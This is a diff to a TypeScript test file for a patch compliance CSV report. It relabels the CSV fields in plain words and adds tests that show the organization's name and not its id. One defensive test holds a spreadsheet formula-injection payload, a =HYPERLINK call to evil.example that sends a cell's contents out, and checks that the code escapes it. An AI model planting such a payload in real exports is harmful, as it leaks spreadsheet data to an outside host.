@@ -85,6 +85,7 @@ vi.mock('../db/schema', () => ({
     id: 'devices.id', orgId: 'devices.orgId', siteId: 'devices.siteId',
     isEphemeral: 'devices.isEphemeral',
   },
+  organizations: { id: 'organizations.id', name: 'organizations.name' },
   patches: { id: 'patches.id', source: 'patches.source', severity: 'patches.severity' },
 }));
 
@@ -197,6 +198,13 @@ function installSelects() {
               groupBy: vi.fn().mockResolvedValue(state.statusRows),
             }),
           }),
+        }),
+      }),
+    } as never)
+    .mockReturnValueOnce({
+      from: vi.fn().mockReturnValue({
+        where: vi.fn().mockReturnValue({
+          limit: vi.fn().mockResolvedValue([{ name: 'Acme Corp' }]),
         }),
       }),
     } as never);
@@ -470,13 +478,19 @@ describe('patch compliance report container image term (W06)', () => {
     return String(vi.mocked(writeFile).mock.calls[0]![1]).split('\n');
   };
 
-  it('writes the same CSV as before when the org has no workload rows', async () => {
+  it('has no image rows when the org has no workload rows', async () => {
     const lines = await run();
     expect(imageTermsMock).toHaveBeenCalledWith({ orgIds: [ORG_ID], siteIds: [SITE_A] });
     // installed / total, total including the failed row
-    expect(lines).toContain('"compliance_percent","50"');
-    expect(lines.at(-1)).toBe('"compliance_percent","50"');
+    expect(lines).toContain('"Compliance (%)","50"');
+    expect(lines.at(-1)).toBe('"Compliance (%)","50"');
     expect(lines.join('\n')).not.toContain('images');
+  });
+
+  it('names the organization, not its id', async () => {
+    const lines = await run();
+    expect(lines).toContain('"Organization","Acme Corp"');
+    expect(lines.join('\n')).not.toContain(ORG_ID);
   });
 
   it('folds stale and current images in and appends the image rows', async () => {
@@ -486,22 +500,22 @@ describe('patch compliance report container image term (W06)', () => {
     ]));
     const lines = await run();
     // (2 installed + 1 current) / (4 total + 2 stale + 1 current)
-    expect(lines).toContain('"compliance_percent","43"');
-    expect(lines.slice(-3)).toEqual(['"stale_images","2"', '"current_images","1"', '"images_not_checked","3"']);
-    expect(lines).toContain('"total","4"');
+    expect(lines).toContain('"Compliance (%)","43"');
+    expect(lines.slice(-3)).toEqual(['"Container images out of date","2"', '"Container images up to date","1"', '"Container images not checked","3"']);
+    expect(lines).toContain('"Patches, total","4"');
     expect(state.updateSets.at(-1)).toEqual(expect.objectContaining({ rowCount: 4 }));
   });
 
   it('names the devices without a scan, and has no percentage when none was scanned', async () => {
     scanCountsMock.mockResolvedValueOnce({ scanned: 4, notScanned: 2 });
     const lines = await run();
-    expect(lines).toEqual(expect.arrayContaining(['"scanned_devices","4"', '"not_scanned_devices","2"', '"compliance_percent","50"']));
+    expect(lines).toEqual(expect.arrayContaining(['"Devices scanned","4"', '"Devices not scanned","2"', '"Compliance (%)","50"']));
 
     vi.mocked(writeFile).mockClear();
     state.report = report();
     state.statusRows = [];
     scanCountsMock.mockResolvedValueOnce({ scanned: 0, notScanned: 9 });
-    expect(await run()).toEqual(expect.arrayContaining(['"not_scanned_devices","9"', '"compliance_percent",""']));
+    expect(await run()).toEqual(expect.arrayContaining(['"Devices not scanned","9"', '"Compliance (%)",""']));
   });
 
   it('a severity-filtered report excludes the term', async () => {
@@ -509,7 +523,7 @@ describe('patch compliance report container image term (W06)', () => {
     imageTermsMock.mockResolvedValue(new Map([['d1', { stale: 9, current: 0, unknown: 0 }]]));
     const lines = await run();
     expect(imageTermsMock).not.toHaveBeenCalled();
-    expect(lines).toContain('"compliance_percent","50"');
+    expect(lines).toContain('"Compliance (%)","50"');
     expect(lines.join('\n')).not.toContain('images');
   });
 });
@@ -533,25 +547,37 @@ describe('formatComplianceCsv', () => {
   it('neutralizes a =HYPERLINK payload in a metric value', () => {
     const csv = formatComplianceCsv(
       '=HYPERLINK("https://evil.example/?c="&A1,"x")',
-      ORG_ID,
+      'Acme Corp',
       null,
       null,
       summary,
     );
 
-    const reportIdLine = csv.split('\n').find((line) => line.startsWith('"report_id"'))!;
+    const reportIdLine = csv.split('\n').find((line) => line.startsWith('"Report ID"'))!;
     expect(reportIdLine).toBe(
-      `"report_id","'=HYPERLINK(""https://evil.example/?c=""&A1,""x"")"`,
+      `"Report ID","'=HYPERLINK(""https://evil.example/?c=""&A1,""x"")"`,
     );
     expect(csv).not.toContain(',"=HYPERLINK');
   });
 
   it('escapes the header row and every metric name', () => {
-    const csv = formatComplianceCsv(REPORT_ID, ORG_ID, null, null, summary);
+    const csv = formatComplianceCsv(REPORT_ID, 'Acme Corp', null, null, summary);
     const lines = csv.split('\n');
-    expect(lines[0]).toBe('"metric","value"');
-    expect(lines).toContain(`"org_id","${ORG_ID}"`);
-    expect(lines).toContain('"compliance_percent","66.7"');
-    expect(lines).toContain('"source","all"');
+    expect(lines[0]).toBe('"Metric","Value"');
+    expect(lines).toContain('"Organization","Acme Corp"');
+    expect(lines).toContain('"Compliance (%)","66.7"');
+    expect(lines).toContain('"Patch source","All"');
+  });
+
+  it('names every line in words, without a code', () => {
+    const csv = formatComplianceCsv(REPORT_ID, 'Acme Corp', 'third_party', 'critical', {
+      ...summary, containerImages: { stale: 1, current: 2, unknown: 3 },
+    });
+    const lines = csv.split('\n');
+    expect(lines).toHaveLength(18);
+    expect(csv).not.toMatch(/_/);
+    expect(lines).toContain('"Patch source","Third party"');
+    expect(lines).toContain('"Severity","Critical"');
+    expect(lines).toContain('"Devices not scanned","1"');
   });
 });
